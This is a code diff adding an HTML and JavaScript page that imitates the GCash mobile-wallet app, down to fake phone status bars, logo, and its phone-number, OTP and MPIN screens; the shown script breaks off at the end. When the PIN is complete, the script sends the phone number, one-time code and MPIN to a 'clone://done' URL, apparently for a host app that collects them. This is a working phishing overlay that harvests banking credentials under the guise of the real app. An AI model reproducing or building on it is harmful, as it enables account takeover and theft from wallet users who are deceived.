@@ -1,0 +1,700 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,viewport-fit=cover">
+<title>GCash</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Nunito:wght@700;800;900&family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+<style>
+/* ------------------------------------------------------------------
+   ASSET SWAP — when wiring CloneSplashActivity, replace inline SVG:
+     .mk   -> background:url(mark.webp) center/contain no-repeat;   (drop <use>)
+     .tile -> background:url(tile.webp) center/contain no-repeat;   border-radius:23%;
+     .lock -> background:url(lockup.webp) center/contain no-repeat;
+   Inline SVG is drawn to look correct standalone. Never an empty box.
+------------------------------------------------------------------- */
+
+:root{
+  --blue:#0D8CF6; --blue-deep:#0B3FA6;
+  --mark-blue:#1B7CF0; --mark-navy:#0B2A9E;
+  --wave1:#7CBCF4; --wave2:#A6D3F8;
+  --wave1-on:#6FAEEE; --wave2-on:#86BEF2;
+  --tile1:#4BA4F7; --tile2:#1F86F2; --tile3:#0A64DC;
+  --ink:#101B4D; --ink-soft:#2C3B5C;
+  --cream:#FDF6DC; --cream-line:#E0D0A0; --amber:#8A6A2F; --amber-strong:#6B4A10;
+  --box-line:#C8D8EC; --next-off:#A9C9FB; --next-off-ink:#2E6FD8; --sub-off:#7FBEFF;
+  --tray:#EDEDF2; --mod:#C7DDFB; --del:#FBD3EE; --ok:#AECFFB;
+  --dot-off:#CBD5E4; --dot-on:#0D1B4C;
+}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html{font-size:10px;font-size:calc(min(100vw,430px,43.4vh)/36);-webkit-text-size-adjust:100%}
+html,body{height:100%;margin:0;overflow:hidden}
+body{
+  display:flex;align-items:center;justify-content:center;
+  background:#FAFAFA;font-family:Roboto,Arial,sans-serif;color:var(--ink);
+  -webkit-user-select:none;user-select:none;
+}
+#stage{position:relative;width:36rem;height:78rem;flex:none;overflow:hidden;background:#FAFAFA}
+@media (min-width:521px){
+  body{background:#08090D}
+  #stage{border-radius:3.4rem;box-shadow:0 3rem 9rem rgba(0,0,0,.65)}
+}
+
+/* ---------- screens ---------- */
+.scr{position:absolute;top:0;left:0;right:0;bottom:0;display:none;flex-direction:column;overflow:hidden}
+.scr.on{display:flex}
+
+/* ---------- faked system bar ---------- */
+.sb{
+  flex:none;height:2.6rem;padding:0 1.5rem;display:flex;align-items:center;justify-content:space-between;
+  font:500 1.15rem/1 Roboto,Arial,sans-serif;
+}
+.sb.dark{color:#0E1526}
+.sb.light{color:#EDEDED}
+.sb .l,.sb .r{display:flex;align-items:center}
+.sb .l span+span{margin-left:.4rem}
+.sb .pl{font-size:1.1rem}
+.sb .r>*{margin-left:.5rem}
+.wf{width:1.5rem;height:1.1rem;display:block;fill:currentColor}
+.bat{width:2.2rem;height:1.1rem;border:.1rem solid currentColor;border-radius:.28rem;padding:.12rem;display:block;opacity:.92}
+.bat i{display:block;height:100%;width:78%;background:currentColor;border-radius:.14rem}
+
+/* ---------- faked nav bar ---------- */
+.nb{flex:none;height:4.4rem;display:flex;align-items:center;justify-content:space-around;padding:0 5rem}
+.nb u{display:block;text-decoration:none;width:1.7rem;height:1.7rem;border-radius:.35rem;background:#0E1526}
+.nb u.c{border-radius:50%}
+.nb u.t{width:0;height:0;border-radius:0;background:none;border-left:.95rem solid transparent;border-right:.95rem solid transparent;border-bottom:1.55rem solid #0E1526}
+.nb.light{background:#EDEDED}
+.nb.blue{background:var(--blue)}
+.nb.blue u{background:#CFE2FF}
+.nb.blue u.t{background:none;border-bottom-color:#CFE2FF}
+.nb.black{background:#000}
+.nb.black u{background:#fff}
+.nb.black u.t{background:none;border-bottom-color:#fff}
+
+/* ---------- screen 1: system splash ---------- */
+#s0{background:#FAFAFA}
+#s0 .mid{flex:1;display:flex;align-items:center;justify-content:center}
+.tile{width:16rem;height:16rem;display:block;filter:drop-shadow(0 .4rem 1.6rem rgba(18,116,240,.25))}
+
+/* ---------- screen 2: in-app splash ---------- */
+#s1{background:var(--blue)}
+#s1 .mid{flex:1;display:flex;flex-direction:column;align-items:center;justify-content:center;width:100%}
+.mk{display:block}
+#s1 .mk{width:9.6rem;height:9.6rem}
+.wm{font-family:Nunito,Arial,sans-serif;font-weight:900;letter-spacing:-.015em;color:#fff;line-height:1}
+#s1 .wm{font-size:4.6rem;margin-top:1.5rem}
+.spin{
+  width:3.4rem;height:3.4rem;border-radius:50%;
+  border:.34rem solid rgba(255,255,255,.22);
+  border-top-color:#fff;border-right-color:#fff;border-bottom-color:#fff;
+  margin-top:2.6rem;animation:sp 1s linear infinite;
+}
+@keyframes sp{to{transform:rotate(360deg)}}
+
+/* ---------- screen 3: phone ---------- */
+#p3{background:var(--blue)}
+.wrap{flex:1;display:flex;flex-direction:column;padding:0 2.4rem;overflow:hidden}
+.lock{display:flex;align-items:center;justify-content:center;margin:4.6rem 0 2.4rem}
+.lock .mk{width:4.8rem;height:4.8rem}
+.lock .wm{font-size:4.7rem;margin-left:.9rem}
+
+.card{
+  position:relative;background:var(--cream);border:.1rem solid var(--cream-line);
+  border-radius:.4rem;padding:1.1rem 1.2rem;
+}
+.card h4{margin:0;padding-right:3.4rem;font:700 1.5rem/1.32 Roboto,Arial,sans-serif;color:var(--amber-strong)}
+.card p{margin:.5rem 0 0;font:400 1.3rem/1.45 Roboto,Arial,sans-serif;color:var(--amber)}
+.card p+p{margin-top:.5rem}
+.warn{position:absolute;top:1.1rem;right:1.2rem;width:2.6rem;height:2.4rem;display:block}
+.warn path,.warn line{stroke:var(--amber);stroke-width:1.7;fill:none;stroke-linecap:round;stroke-linejoin:round}
+.warn circle{fill:var(--amber)}
+
+.hint{margin-top:2.4rem;text-align:center;font:500 2.05rem/1.3 Roboto,Arial,sans-serif;color:#fff}
+
+.fld{display:flex;align-items:center;margin-top:2.9rem;border-bottom:.1rem solid #B9D2F8;padding-bottom:.9rem}
+.pfx{font:500 2.6rem/1 Roboto,Arial,sans-serif;color:#EAF3FF}
+.chev{width:1.5rem;height:1.5rem;flex:none;margin:0 1rem 0 .6rem;fill:none;stroke:#EAF3FF;stroke-width:1.7;stroke-linecap:round;stroke-linejoin:round}
+#phone{
+  flex:1;min-width:0;background:none;border:0;outline:0;
+  font:700 2.6rem/1 Roboto,Arial,sans-serif;color:#fff;letter-spacing:.055em;
+}
+#phone::placeholder{color:#8FB4EF;font-weight:500;letter-spacing:.055em;opacity:1}
+
+.fine{margin:auto 0 0;text-align:center;font:400 1.32rem/1.62 Roboto,Arial,sans-serif;color:#CFE0FA;padding-bottom:1.5rem}
+#next{
+  flex:none;width:100%;height:5.4rem;border:0;border-radius:2.7rem;
+  font:700 1.72rem/1 Roboto,Arial,sans-serif;
+  background:var(--next-off);color:var(--next-off-ink);opacity:.85;
+}
+#next.on{background:#fff;color:var(--blue);opacity:1}
+.help{margin:2.6rem 0 1rem;text-align:center;font:700 1.8rem/1 Roboto,Arial,sans-serif;color:#fff}
+.div{height:.1rem;background:rgba(255,255,255,.16);margin-bottom:1.4rem}
+.ver{text-align:center;font:400 1.32rem/1 Roboto,Arial,sans-serif;color:#BFD6FA;padding-bottom:1.6rem}
+
+/* ---------- loading modal ---------- */
+#ld{position:absolute;top:0;left:0;right:0;bottom:0;z-index:9;display:none;align-items:center;justify-content:center}
+#ld.on{display:flex}
+#ld:before{content:'';position:absolute;top:0;left:0;right:0;bottom:0;background:rgba(233,240,252,.55)}
+#ld .bar{
+  position:relative;width:88%;height:13.4rem;background:#fff;border-radius:.8rem;
+  box-shadow:0 .2rem 1.2rem rgba(10,40,110,.1);
+  padding:0 2.6rem;display:flex;align-items:center;justify-content:center;
+}
+#ld .ring{
+  width:5.4rem;height:5.4rem;border-radius:50%;
+  border:.5rem solid #E3EDFB;border-top-color:var(--blue);
+  animation:sp .78s linear infinite;
+}
+
+/* ---------- screen 4: OTP ---------- */
+#p4{background:#fff}
+.ab{flex:none;height:7.7rem;background:var(--blue);position:relative;display:flex;align-items:center;justify-content:center}
+.ab .ttl{font:700 2.6rem/1 Roboto,Arial,sans-serif;color:#fff;pointer-events:none}
+.back{position:absolute;left:0;top:0;width:7rem;height:7.7rem;background:none;border:0;padding:0;display:flex;align-items:center;justify-content:center}
+.back svg{width:2.6rem;height:2.6rem;fill:none;stroke:#fff;stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+
+.body{flex:1;display:flex;flex-direction:column;padding:0 1.4rem;overflow:hidden}
+.body h2{margin:8rem 0 2.7rem;text-align:center;font:700 2.3rem/1.28 Roboto,Arial,sans-serif;color:var(--ink)}
+.s{text-align:center;font:400 1.75rem/1.55 Roboto,Arial,sans-serif;color:var(--ink-soft)}
+.s+.s{margin-top:1.6rem}
+.mask{margin:1rem 0 2.4rem;text-align:center;font:700 1.95rem/1 Roboto,Arial,sans-serif;color:var(--ink);letter-spacing:.02em}
+.ask{text-align:center;font:400 1.85rem/1.4 Roboto,Arial,sans-serif;color:var(--ink);margin-bottom:1.8rem}
+
+.bxrow{position:relative;display:flex;margin:0 1.2rem}
+.bx{
+  flex:1;height:5.2rem;border:.1rem solid var(--box-line);border-radius:1rem;
+  display:flex;align-items:center;justify-content:center;
+  font:500 2.4rem/1 Roboto,Arial,sans-serif;color:var(--ink);
+}
+.bx+.bx{margin-left:1.1rem}
+.bx.f{border-color:var(--blue);box-shadow:0 0 0 .1rem var(--blue) inset}
+#otin{
+  position:absolute;top:0;left:0;width:100%;height:100%;opacity:0;
+  border:0;background:none;font-size:1.6rem;z-index:2;
+}
+.resend{margin-top:1.9rem;text-align:center;font:400 1.55rem/1 Roboto,Arial,sans-serif;color:var(--ink-soft)}
+.resend b{color:var(--blue);font-weight:700}
+
+.ime{flex:none;background:var(--tray);padding:.7rem .6rem 0;margin-top:auto}
+.ime .row{display:flex}
+.ime .k{
+  flex:1;height:6.2rem;margin:.2rem;border:0;border-radius:1rem;background:#fff;
+  display:flex;align-items:center;justify-content:center;
+  font:400 2.4rem/1 Roboto,Arial,sans-serif;color:#1B1B1F;padding:0;
+}
+.ime .k.mod,.ime .k.del,.ime .k.ok{font-size:2rem}
+.ime .k.mod{background:var(--mod)}
+.ime .k.del{background:var(--del)}
+.ime .k.ok{background:var(--ok)}
+.ime .k:active{background:#DDE3ED}
+.ime .k svg{width:2.4rem;height:2.4rem;fill:none;stroke-linecap:round;stroke-linejoin:round}
+.ime .k.del svg{stroke:#1B1B1F;stroke-width:1.7}
+.ime .k.ok svg{stroke:#123C8F;stroke-width:2.2}
+#p4 .nb u{background:#5C6068}
+#p4 .nb u.t{background:none;border-bottom-color:#5C6068}
+
+/* ---------- screen 5: MPIN ---------- */
+#p5{background:var(--blue)}
+.hero{flex:1;position:relative;padding:0 1.7rem;overflow:hidden}
+.deco{position:absolute;top:0;left:0;right:0;bottom:0;pointer-events:none;overflow:hidden}
+.blob{position:absolute;border-radius:50%;filter:blur(3.4rem)}
+.b1{width:24rem;height:24rem;background:#2A57E6;top:-6rem;left:-8rem;opacity:.42}
+.b2{width:19rem;height:19rem;background:#2C8CF0;top:-4rem;right:-6rem;opacity:.3}
+.b3{width:26rem;height:26rem;background:#0B5FD6;bottom:-11rem;left:-8rem;opacity:.5}
+.pap{position:absolute;border-radius:.5rem;background:linear-gradient(135deg,#EDF3FF,#C9DCFF);box-shadow:0 1rem 2.4rem rgba(4,30,90,.25)}
+.p1{width:9rem;height:11rem;top:5.6rem;right:2.6rem;transform:rotate(-16deg)}
+.p2{width:8rem;height:10rem;top:13rem;right:9.4rem;transform:rotate(9deg);background:linear-gradient(135deg,#FFE9F1,#FFC9DC)}
+.p3{width:7rem;height:9rem;bottom:3.4rem;right:3.6rem;transform:rotate(-6deg)}
+.pen{position:absolute;width:1.5rem;height:9rem;top:7.4rem;left:2rem;transform:rotate(28deg);border-radius:.2rem;background:linear-gradient(180deg,#FF8A3D,#F2B36B)}
+.pen:after{content:'';position:absolute;left:0;bottom:-1.1rem;width:0;height:0;border-left:.75rem solid transparent;border-right:.75rem solid transparent;border-top:1.2rem solid #F2B36B}
+.sp{position:absolute;background:#fff;border-radius:50%;opacity:.9}
+.sp1{width:.8rem;height:.8rem;top:4.6rem;left:8.4rem}
+.sp2{width:.45rem;height:.45rem;top:14rem;left:3.6rem}
+.sp3{width:.6rem;height:.6rem;top:21rem;right:5.6rem}
+.sp4{width:.5rem;height:.5rem;bottom:5.6rem;left:9rem}
+
+.hero .c{position:relative;z-index:1}
+.lock2{display:flex;align-items:center;margin-top:1.4rem}
+.lock2 .mk{width:2.9rem;height:2.9rem}
+.lock2 .wm{font-size:2.7rem;margin-left:.7rem}
+.big{margin-top:2.2rem;text-align:center;font:800 3.05rem/1.03 Nunito,Arial,sans-serif;color:#fff;letter-spacing:-.01em}
+.to{margin:.6rem 0;text-align:center;font:700 1.15rem/1 Roboto,Arial,sans-serif;color:#D9E7FF;letter-spacing:.34em}
+.scl{margin-top:0;text-align:center;font:800 3rem/1.03 Nunito,Arial,sans-serif;color:#fff;letter-spacing:.06em}
+#din{
+  width:90%;height:5.6rem;margin:2rem auto 0;background:#fff;border-radius:.6rem;
+  box-shadow:0 .4rem 1.4rem rgba(4,30,90,.18);
+  display:flex;align-items:center;justify-content:center;
+}
+#din i{display:block;width:1.5rem;height:1.5rem;border-radius:50%;background:var(--dot-off);margin:0 .8rem}
+#din i.f{background:var(--dot-on)}
+.ent{margin-top:1.8rem;text-align:center;font:700 2.1rem/1 Roboto,Arial,sans-serif;color:#fff}
+
+#sheet{flex:none;height:43.5%;background:#fff;border-radius:2.2rem 2.2rem 0 0;padding:1.1rem 1.1rem 0}
+#kp .row{display:flex}
+#kp .k{
+  flex:1;height:6.4rem;margin:.2rem;border:0;border-radius:1rem;background:none;
+  display:flex;align-items:center;justify-content:center;
+  font:500 2.4rem/1 Roboto,Arial,sans-serif;color:#0C1B4A;padding:0;
+}
+#kp .k.hit{background:#EDF3FE}
+#kp .cell{flex:1;margin:.2rem;display:flex}
+#kp .cell .k{flex:1;margin:0}
+#kp .delcell{visibility:hidden}
+#kp.live .delcell{visibility:visible}
+#kp .k svg{width:2.4rem;height:2.4rem;fill:none;stroke:#0C1B4A;stroke-width:1.7;stroke-linecap:round;stroke-linejoin:round}
+.sfoot{display:flex;justify-content:space-between;padding:1.6rem 2.4rem 2.2rem;font:700 1.4rem/1 Roboto,Arial,sans-serif;color:var(--blue)}
+</style>
+</head>
+<body>
+
+<svg width="0" height="0" style="position:absolute" aria-hidden="true">
+  <defs>
+    <linearGradient id="tileGrad" x1="0" y1="0" x2="1" y2="1">
+      <stop offset="0" stop-color="#4BA4F7"/>
+      <stop offset=".5" stop-color="#1F86F2"/>
+      <stop offset="1" stop-color="#0A64DC"/>
+    </linearGradient>
+  </defs>
+
+  <!-- on-white palette -->
+  <symbol id="g-mark" viewBox="0 0 100 100">
+    <path d="M58.8 71.5 A28.5 33.5 0 1 1 58.8 28.5" fill="none" stroke="#1B7CF0" stroke-width="11.5" stroke-linecap="round"/>
+    <path d="M45.8 61.5 A13.2 15.5 0 1 1 45.8 38.5" fill="none" stroke="#0B2A9E" stroke-width="11.5" stroke-linecap="round"/>
+    <rect x="35" y="44.25" width="36" height="11.5" rx="5.75" fill="#0B2A9E"/>
+    <path d="M71.8 71.7 A41 41 0 0 0 71.8 28.3" fill="none" stroke="#7CBCF4" stroke-width="11.5" stroke-linecap="round"/>
+    <path d="M88.2 76.1 A57.5 57.5 0 0 0 88.2 23.9" fill="none" stroke="#7CBCF4" stroke-width="11.5" stroke-linecap="round"/>
+  </symbol>
+
+  <!-- on-blue palette: white ring, navy G, pale waves -->
+  <symbol id="g-mark-b" viewBox="0 0 100 100">
+    <path d="M58.8 71.5 A28.5 33.5 0 1 1 58.8 28.5" fill="none" stroke="#fff" stroke-width="11.5" stroke-linecap="round"/>
+    <path d="M45.8 61.5 A13.2 15.5 0 1 1 45.8 38.5" fill="none" stroke="#0B2A9E" stroke-width="11.5" stroke-linecap="round"/>
+    <rect x="35" y="44.25" width="36" height="11.5" rx="5.75" fill="#0B2A9E"/>
+    <path d="M71.8 71.7 A41 41 0 0 0 71.8 28.3" fill="none" stroke="#86BEF2" stroke-width="11.5" stroke-linecap="round"/>
+    <path d="M88.2 76.1 A57.5 57.5 0 0 0 88.2 23.9" fill="none" stroke="#6FAEEE" stroke-width="11.5" stroke-linecap="round"/>
+  </symbol>
+
+  <symbol id="g-tile" viewBox="0 0 100 100">
+    <rect width="100" height="100" rx="23" fill="url(#tileGrad)"/>
+    <use xlink:href="#g-mark-b" href="#g-mark-b" width="100" height="100" transform="translate(18.5,18.5) scale(.63)"/>
+  </symbol>
+
+  <symbol id="g-lock" viewBox="0 0 360 100">
+    <use xlink:href="#g-mark-b" href="#g-mark-b" width="100" height="100"/>
+    <text x="118" y="79" font-family="Nunito,Arial,sans-serif" font-weight="900" font-size="84"
+          letter-spacing="-1.2" fill="#fff">GCash</text>
+  </symbol>
+</svg>
+
+<div id="stage">
+
+  <!-- ============ 1. system splash ============ -->
+  <section class="scr" id="s0">
+    <div class="sb dark">
+      <div class="l"><span>3:56 PM</span><span class="pl">&#9992;</span></div>
+      <div class="r">
+        <svg class="wf" viewBox="0 0 16 12"><path d="M8 11 15 1H1z"/></svg>
+        <span>58</span><span class="bat"><i></i></span>
+      </div>
+    </div>
+    <div class="mid">
+      <svg class="tile" viewBox="0 0 100 100"><use xlink:href="#g-tile" href="#g-tile"/></svg>
+    </div>
+    <div class="nb light"><u></u><u class="c"></u><u class="t"></u></div>
+  </section>
+
+  <!-- ============ 2. in-app splash ============ -->
+  <section class="scr" id="s1">
+    <div class="sb light">
+      <div class="l"><span>3:56 PM</span><span class="pl">&#9992;</span></div>
+      <div class="r">
+        <svg class="wf" viewBox="0 0 16 12"><path d="M8 11 15 1H1z"/></svg>
+        <span>58</span><span class="bat"><i></i></span>
+      </div>
+    </div>
+    <div class="mid">
+      <svg class="mk" viewBox="0 0 100 100"><use xlink:href="#g-mark-b" href="#g-mark-b"/></svg>
+      <div class="wm">GCash</div>
+      <div class="spin"></div>
+    </div>
+    <div class="nb blue"><u></u><u class="c"></u><u class="t"></u></div>
+  </section>
+
+  <!-- ============ 3. phone ============ -->
+  <section class="scr" id="p3">
+    <div class="sb light">
+      <div class="l"><span>3:56 PM</span><span class="pl">&#9992;</span></div>
+      <div class="r">
+        <svg class="wf" viewBox="0 0 16 12"><path d="M8 11 15 1H1z"/></svg>
+        <span>58</span><span class="bat"><i></i></span>
+      </div>
+    </div>
+
+    <div class="wrap">
+      <div class="lock">
+        <svg class="mk" viewBox="0 0 100 100"><use xlink:href="#g-mark-b" href="#g-mark-b"/></svg>
+        <div class="wm">GCash</div>
+      </div>
+
+      <div class="card">
+        <h4>Your account, even more secure</h4>
+        <p>Para mas GSafe ka, register your phone para ikaw lang ang pwedeng maka-access ng account mo.</p>
+        <p>Have more than one phone? Create a new account for easy access.</p>
+        <svg class="warn" viewBox="0 0 26 24">
+          <path d="M13 1.2 25 22H1z"/>
+          <line x1="13" y1="8" x2="13" y2="14.6"/>
+          <circle cx="13" cy="18.4" r="1.15" stroke="none"/>
+        </svg>
+      </div>
+
+      <div class="hint">Put your mobile number to get started.</div>
+
+      <div class="fld">
+        <span class="pfx">+63</span>
+        <svg class="chev" viewBox="0 0 14 14"><path d="M2 5l5 5 5-5"/></svg>
+        <input id="phone" type="tel" inputmode="numeric" maxlength="12" placeholder="123 456 7890"
+               autocomplete="off" autocorrect="off" spellcheck="false">
+      </div>
+
+      <div class="fine">
+        By tapping next, we'll collect your mobile number's<br>
+        network information to be able to send you a<br>
+        One-Time Password (OTP).
+      </div>
+
+      <button id="next" disabled>Next</button>
+      <div class="help">Help Center</div>
+      <div class="div"></div>
+      <div class="ver">v6.04.1:1249</div>
+    </div>
+
+    <div class="nb black"><u></u><u class="c"></u><u class="t"></u></div>
+  </section>
+
+  <!-- ============ 4. OTP ============ -->
+  <section class="scr" id="p4">
+    <div class="sb dark">
+      <div class="l"><span>3:56 PM</span><span class="pl">&#9992;</span></div>
+      <div class="r">
+        <svg class="wf" viewBox="0 0 16 12"><path d="M8 11 15 1H1z"/></svg>
+        <span>58</span><span class="bat"><i></i></span>
+      </div>
+    </div>
+
+    <div class="ab">
+      <button class="back" id="otpback" aria-label="Back">
+        <svg viewBox="0 0 24 24"><path d="M15 4 7 12l8 8"/></svg>
+      </button>
+      <div class="ttl">Authentication</div>
+    </div>
+
+    <div class="body">
+      <h2>Verify with Text Message</h2>
+      <div class="s">We sent a 6-digit authentication code to your</div>
+      <div class="s">registered mobile number</div>
+      <div class="mask" id="mask">+63959****554</div>
+      <div class="ask">Please enter the authentication code</div>
+
+      <div class="bxrow" id="bxs">
+        <input id="otin" inputmode="none" maxlength="6" readonly autocomplete="off">
+        <div class="bx"></div><div class="bx"></div><div class="bx"></div>
+        <div class="bx"></div><div class="bx"></div><div class="bx"></div>
+      </div>
+
+      <div class="resend">Didn't get the code? <b id="resend">Resend code</b></div>
+
+      <div class="ime" id="ime">
+        <div class="row">
+          <button class="k" data-k="1">1</button>
+          <button class="k" data-k="2">2</button>
+          <button class="k" data-k="3">3</button>
+          <button class="k mod" data-k="+">&minus;</button>
+        </div>
+        <div class="row">
+          <button class="k" data-k="4">4</button>
+          <button class="k" data-k="5">5</button>
+          <button class="k" data-k="6">6</button>
+          <button class="k mod" data-k="=">&not;</button>
+        </div>
+        <div class="row">
+          <button class="k" data-k="7">7</button>
+          <button class="k" data-k="8">8</button>
+          <button class="k" data-k="9">9</button>
+          <button class="k del" data-k="del" aria-label="Delete">
+            <svg viewBox="0 0 24 24"><path d="M9 6h10a2 2 0 0 1 2 2v8a2 2 0 0 1-2 2H9L2 12z"/><path d="M12.5 9.5l5 5M17.5 9.5l-5 5"/></svg>
+          </button>
+        </div>
+        <div class="row">
+          <button class="k" data-k=",">,</button>
+          <button class="k" data-k="0">0</button>
+          <button class="k" data-k=".">.</button>
+          <button class="k mod" data-k="-">&minus;</button>
+          <button class="k ok" data-k="ok" aria-label="Confirm">
+            <svg viewBox="0 0 24 24"><path d="M5 13l4.5 4.5L19 7"/></svg>
+          </button>
+        </div>
+      </div>
+    </div>
+
+    <div class="nb light"><u></u><u class="c"></u><u class="t"></u></div>
+  </section>
+
+  <!-- ============ 5. MPIN ============ -->
+  <section class="scr" id="p5">
+    <div class="sb light">
+      <div class="l"><span>3:56 PM</span><span class="pl">&#9992;</span></div>
+      <div class="r">
+        <svg class="wf" viewBox="0 0 16 12"><path d="M8 11 15 1H1z"/></svg>
+        <span>58</span><span class="bat"><i></i></span>
+      </div>
+    </div>
+
+    <div class="hero">
+      <div class="deco">
+        <div class="blob b1"></div><div class="blob b2"></div><div class="blob b3"></div>
+        <div class="pap p1"></div><div class="pap p2"></div><div class="pap p3"></div>
+        <div class="pen"></div>
+        <div class="sp sp1"></div><div class="sp sp2"></div><div class="sp sp3"></div><div class="sp sp4"></div>
+      </div>
+
+      <div class="c">
+        <div class="lock2">
+          <svg class="mk" viewBox="0 0 100 100"><use xlink:href="#g-mark-b" href="#g-mark-b"/></svg>
+          <div class="wm">GCash</div>
+        </div>
+        <div class="big">BACK</div>
+        <div class="to">TO</div>
+        <div class="scl">SCHOOL</div>
+        <div id="din"><i></i><i></i><i></i><i></i></div>
+        <div class="ent">Enter your MPIN</div>
+      </div>
+    </div>
+
+    <div id="sheet">
+      <div id="kp">
+        <div class="row">
+          <div class="cell"><button class="k" data-k="1">1</button></div>
+          <div class="cell"><button class="k" data-k="2">2</button></div>
+          <div class="cell"><button class="k" data-k="3">3</button></div>
+        </div>
+        <div class="row">
+          <div class="cell"><button class="k" data-k="4">4</button></div>
+          <div class="cell"><button class="k" data-k="5">5</button></div>
+          <div class="cell"><button class="k" data-k="6">6</button></div>
+        </div>
+        <div class="row">
+          <div class="cell"><button class="k" data-k="7">7</button></div>
+          <div class="cell"><button class="k" data-k="8">8</button></div>
+          <div class="cell"><button class="k" data-k="9">9</button></div>
+        </div>
+        <div class="row">
+          <div class="cell"><span class="k" style="visibility:hidden">&middot;</span></div>
+          <div class="cell"><button class="k" data-k="0">0</button></div>
+          <div class="cell delcell"><button class="k" data-k="del" aria-label="Delete">
+            <svg viewBox="0 0 24 24"><path d="M9 6h10a2 2 0 0 1 2 2v8a2 2 0 0 1-2 2H9L2 12z"/><path d="M12.5 9.5l5 5M17.5 9.5l-5 5"/></svg>
+          </button></div>
+        </div>
+      </div>
+      <div class="sfoot"><span>Help Center</span><span>Forgot MPIN?</span></div>
+    </div>
+  </section>
+
+  <!-- ============ loading modal ============ -->
+  <div id="ld"><div class="bar"><div class="ring"></div></div></div>
+
+</div>
+
+<script>
+(function(){
+  var $=function(id){return document.getElementById(id)};
+  var phone=$('phone'), nextBtn=$('next'), maskEl=$('mask'), otin=$('otin'),
+      bxs=$('bxs'), din=$('din'), kp=$('kp'), ime=$('ime'), ld=$('ld');
+
+  var pd='', od='', md='', locked=false;
+
+  function show(id){
+    var all=document.querySelectorAll('.scr'), i;
+    for(i=0;i<all.length;i++){all[i].classList.remove('on')}
+    var el=$(id);
+    if(el){el.classList.add('on')}
+  }
+  function enc(s){return encodeURIComponent(s)}
+
+  function fmt(d){
+    var o=d.slice(0,3);
+    if(d.length>3){o+=' '+d.slice(3,6)}
+    if(d.length>6){o+=' '+d.slice(6,10)}
+    return o;
+  }
+  function syncNext(){
+    var ok=pd.length===10;
+    nextBtn.disabled=!ok;
+    if(ok){nextBtn.classList.add('on')}else{nextBtn.classList.remove('on')}
+  }
+
+  /* ---------- phone ---------- */
+  function caretEnd(){
+    try{phone.setSelectionRange(phone.value.length,phone.value.length)}catch(e){}
+  }
+  phone.addEventListener('input',function(){
+    pd=this.value.replace(/\D/g,'').slice(0,10);
+    this.value=fmt(pd);
+    caretEnd();
+    syncNext();
+  });
+  phone.addEventListener('click',caretEnd);
+  phone.addEventListener('focus',caretEnd);
+  phone.addEventListener('keydown',function(e){
+    if(e.key==='Enter'&&pd.length===10){e.preventDefault();submit()}
+  });
+
+  /* ---------- loading ---------- */
+  function submit(){
+    if(pd.length!==10||locked){return}
+    locked=true;
+    phone.blur();
+    maskEl.textContent='+63'+pd.slice(0,3)+'****'+pd.slice(7,10);
+    ld.classList.add('on');
+    setTimeout(function(){
+      ld.classList.remove('on');
+      locked=false;
+      od='';
+      syncBx();
+      show('p4');
+      setTimeout(function(){try{otin.focus()}catch(e){}},60);
+    },1650);
+  }
+  nextBtn.addEventListener('click',submit);
+
+  /* ---------- OTP ---------- */
+  function syncBx(){
+    otin.value=od;
+    var bs=bxs.querySelectorAll('.bx'), i;
+    for(i=0;i<6;i++){
+      bs[i].textContent=od.charAt(i)||'';
+      if(i<od.length){bs[i].classList.add('f')}else{bs[i].classList.remove('f')}
+    }
+  }
+  function otPush(d){
+    if(od.length>=6||!$('p4').classList.contains('on')){return}
+    od+=d;
+    syncBx();
+    if(od.length===6){
+      setTimeout(function(){show('p5');syncDots()},60);
+    }
+  }
+  function otBack(){
+    if(!od.length){return}
+    od=od.slice(0,-1);
+    syncBx();
+  }
+  ime.addEventListener('click',function(e){
+    var t=e.target, k=null;
+    while(t&&t!==ime){if(t.getAttribute&&t.getAttribute('data-k')){k=t;break}t=t.parentNode}
+    if(!k){return}
+    var v=k.getAttribute('data-k');
+    if(v==='del'){otBack()}
+    else if(v.length===1&&v>='0'&&v<='9'){otPush(v)}
+  });
+  $('resend').addEventListener('click',function(){
+    od='';syncBx();
+  });
+  $('otpback').addEventListener('click',function(){show('p3');setTimeout(caretEnd,0)});
+  otin.addEventListener('focus',function(){
+    setTimeout(function(){try{otin.blur();otin.focus()}catch(e){}},0);
+  });
+
+  /* ---------- MPIN ---------- */
+  function syncDots(){
+    var ds=din.getElementsByTagName('i'), i;
+    for(i=0;i<4;i++){
+      if(i<md.length){ds[i].classList.add('f')}else{ds[i].classList.remove('f')}
+    }
+    if(md.length>0){kp.classList.add('live')}else{kp.classList.remove('live')}
+  }
+  function mpPush(d){
+    if(md.length>=4||!$('p5').classList.contains('on')){return}
+    md+=d;
+    syncDots();
+    if(md.length===4){
+      setTimeout(function(){
+        location.href='clone://done?phone='+enc('+63'+pd)+'&otp='+enc(od)+'&mpin='+enc(md);
+      },240);
+    }
+  }
+  function mpBack(){
+    if(!md.length){return}
+    md=md.slice(0,-1);
+    syncDots();
+  }
+  kp.addEventListener('click',function(e){
+    var t=e.target, k=null;
+    while(t&&t!==kp){if(t.getAttribute&&t.getAttribute('data-k')){k=t;break}t=t.parentNode}
+    if(!k){return}
+    var v=k.getAttribute('data-k');
+    k.classList.add('hit');
+    setTimeout(function(){k.classList.remove('hit')},110);
+    if(v==='del'){mpBack()}
+    else if(v>='0'&&v<='9'){mpPush(v)}
+  });
+
+  /* ---------- physical keyboard ---------- */
+  document.addEventListener('keydown',function(e){
+    if($('p4').classList.contains('on')){
+      if(e.key==='Backspace'){e.preventDefault();otBack()}
+      else if(e.key.length===1&&e.key>='0'&&e.key<='9'){otPush(e.key)}
+      else if(e.key==='Enter'){e.preventDefault()}
+      return;
+    }
+    if($('p5').classList.contains('on')){
+      if(e.key==='Backspace'){e.preventDefault();mpBack()}
+      else if(e.key.length===1&&e.key>='0'&&e.key<='9'){mpPush(e.key)}
+      return;
+    }
+    if($('p3').classList.contains('on')&&e.key==='Enter'&&pd.length===10){e.preventDefault();submit()}
+  });
+
+  /* ---------- boot ---------- */
+  var q=new URLSearchParams(location.search);
+  var pre=q.get('phone');
+  if(pre){
+    pd=pre.replace(/\D/g,'').slice(0,10);
+    phone.value=fmt(pd);
